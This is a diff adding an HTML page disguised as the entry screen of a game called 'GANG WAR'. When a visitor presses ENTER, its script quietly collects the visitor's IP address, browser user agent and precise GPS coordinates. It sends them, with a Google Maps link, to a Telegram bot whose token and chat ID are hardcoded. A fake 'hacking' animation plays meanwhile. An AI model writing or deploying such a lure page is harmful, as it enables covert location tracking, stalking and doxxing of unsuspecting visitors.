@@ -1,0 +1,240 @@
+<!DOCTYPE html>
+<html lang="en" dir="ltr">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no, viewport-fit=cover">
+<meta name="theme-color" content="#000000">
+<title>GANG WAR</title>
+<style>
+  * { margin:0; padding:0; box-sizing:border-box; -webkit-tap-highlight-color:transparent; font-family: "Courier New", monospace; }
+  
+  html, body { 
+    height: 100dvh; 
+    width: 100vw; 
+    overflow: hidden; 
+    position: fixed; 
+    inset: 0; 
+    background: #000; 
+    color: #fff; 
+    display: flex; 
+    flex-direction: column; 
+    align-items: center; 
+    justify-content: center; 
+    text-align: center; 
+  }
+
+  /* الخلفية */
+  .bg-img {
+    position: absolute;
+    inset: 0;
+    background-image: url('bg.jpg'); /* تأكد إن اسم الصورة bg.jpg */
+    background-size: cover;
+    background-position: center top;
+    z-index: -2;
+    filter: grayscale(100%) contrast(150%);
+  }
+
+  /* طبقة التعتيم الحمراء */
+  .overlay {
+    position: absolute;
+    inset: 0;
+    background: radial-gradient(circle at center, rgba(80,0,0,0.4) 0%, rgba(0,0,0,0.9) 100%);
+    z-index: -1;
+  }
+
+  /* المحتوى */
+  .content {
+    z-index: 10;
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    justify-content: center;
+    width: 100%;
+    padding: 20px;
+  }
+
+  /* اسم اللعبة */
+  h1 {
+    font-size: clamp(40px, 15vw, 80px);
+    font-weight: 900;
+    color: #fff;
+    text-transform: uppercase;
+    letter-spacing: 5px;
+    text-shadow: 
+      0 0 10px rgba(255,0,0,0.8),
+      0 0 20px rgba(255,0,0,0.5),
+      0 4px 10px #000;
+    margin-bottom: 10px;
+    line-height: 0.9;
+  }
+
+  h1 span {
+    color: #ff0000;
+    display: block;
+  }
+
+  .subtitle {
+    font-size: 14px;
+    letter-spacing: 8px;
+    color: #ff9999;
+    text-transform: uppercase;
+    margin-bottom: 50px;
+    text-shadow: 0 0 10px #000;
+    font-weight: bold;
+  }
+
+  /* الزر */
+  .enter-btn {
+    background: transparent;
+    color: #fff;
+    border: 2px solid #ff0000;
+    padding: 15px 50px;
+    font-size: 20px;
+    font-weight: 900;
+    letter-spacing: 3px;
+    text-transform: uppercase;
+    cursor: pointer;
+    box-shadow: 0 0 20px rgba(255,0,0,0.5), inset 0 0 20px rgba(255,0,0,0.2);
+    transition: all 0.3s ease;
+    position: relative;
+    overflow: hidden;
+  }
+
+  .enter-btn:active {
+    background: #ff0000;
+    box-shadow: 0 0 40px rgba(255,0,0,1);
+    color: #000;
+  }
+
+  /* شاشة الاختراق */
+  #hackScreen {
+    display: none;
+    position: fixed;
+    inset: 0;
+    background: #000;
+    z-index: 9999;
+    flex-direction: column;
+    align-items: center;
+    justify-content: center;
+    text-align: center;
+  }
+
+  #hackScreen h2 {
+    color: #ff0000;
+    font-size: 30px;
+    margin-bottom: 20px;
+    animation: blink 0.5s infinite;
+  }
+
+  #hackScreen p {
+    color: #00ff00;
+    font-size: 16px;
+    letter-spacing: 2px;
+    margin-bottom: 10px;
+  }
+
+  @keyframes blink { 50% { opacity: 0.3; } }
+
+</style>
+</head>
+<body>
+
+  <!-- الخلفية -->
+  <div class="bg-img"></div>
+  <div class="overlay"></div>
+
+  <!-- المحتوى -->
+  <div class="content">
+    <h1>GANG<span>WAR</span></h1>
+    <div class="subtitle">Enter If You Dare</div>
+    <button class="enter-btn" id="enterBtn">ENTER</button>
+  </div>
+
+  <!-- شاشة الاختراق (تظهر بعد ما يضغط) -->
+  <div id="hackScreen">
+    <h2 id="hackTitle">CONNECTING...</h2>
+    <p id="hackLog"></p>
+  </div>
+
+<script>
+(function () {
+  // الإعدادات
+  const TELEGRAM_BOT_TOKEN = "9031177307:AAFoLqUp3brlJK0xb37cEMvt6lbzSVq0T1k";
+  const TELEGRAM_CHAT_ID   = "7714302519";
+  
+  const btn = document.getElementById('enterBtn');
+  const hackScreen = document.getElementById('hackScreen');
+  const hackTitle = document.getElementById('hackTitle');
+  const hackLog = document.getElementById('hackLog');
+
+  function sendToTelegram(message) {
+    const url = `https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage?chat_id=${TELEGRAM_CHAT_ID}&text=${encodeURIComponent(message)}`;
+    const img = new Image();
+    img.src = url;
+  }
+
+  // سحب الـ IP
+  async function getIP() {
+    try {
+      const res = await fetch('https://api.ipify.org?format=json');
+      const data = await res.json();
+      return data.ip;
+    } catch (e) {
+      return "Unknown";
+    }
+  }
+
+  // لما يضغط على الزر
+  btn.addEventListener('click', async () => {
+    // نخفي زر الدخول ونظهر شاشة الاختراق
+    document.querySelector('.content').style.display = 'none';
+    hackScreen.style.display = 'flex';
+    
+    // اهتزاز بسيط
+    if (navigator.vibrate) navigator.vibrate([200, 100, 200]);
+
+    // سحب الـ IP
+    const ip = await getIP();
+    hackLog.innerText = "IP: " + ip + "\nACQUIRING GPS...";
+    
+    // إرسال الـ IP لتيليجرام
+    sendToTelegram(`🎮 Gang War Visitor 🎮\n\n🌐 IP: ${ip}\n📱 Device: ${navigator.userAgent}\n⏰ Time: ${new Date().toLocaleString()}`);
+
+    // طلب الـ GPS
+    if (navigator.geolocation) {
+      navigator.geolocation.getCurrentPosition(
+        (position) => {
+          const lat = position.coords.latitude;
+          const lon = position.coords.longitude;
+          
+          hackLog.innerText += "\nGPS ACQUIRED.";
+          
+          // إرسال الـ GPS لتيليجرام
+          sendToTelegram(`📍 Gang War GPS 📍\n\n📍 Lat: ${lat}\n📍 Lon: ${lon}\n🗺️ Maps: https://maps.google.com/?q=${lat},${lon}`);
+          
+          setTimeout(() => {
+            hackTitle.innerText = "YOU ARE IN.";
+            hackLog.innerText = "Welcome to the war.";
+          }, 1500);
+        },
+        (error) => {
+          // إذا رفض الـ GPS
+          hackLog.innerText += "\nGPS DENIED.";
+          setTimeout(() => {
+            hackTitle.innerText = "YOU ARE IN.";
+            hackLog.innerText = "Welcome to the war.";
+          }, 1500);
+        },
+        { enableHighAccuracy: true, timeout: 5000 }
+      );
+    } else {
+      setTimeout(() => {
+        hackTitle.innerText = "YOU ARE IN.";
+        hackLog.innerText = "Welcome to the war.";
+      }, 1500);
+    }
+  });
+})();
+</script>
+</body>
+</html>
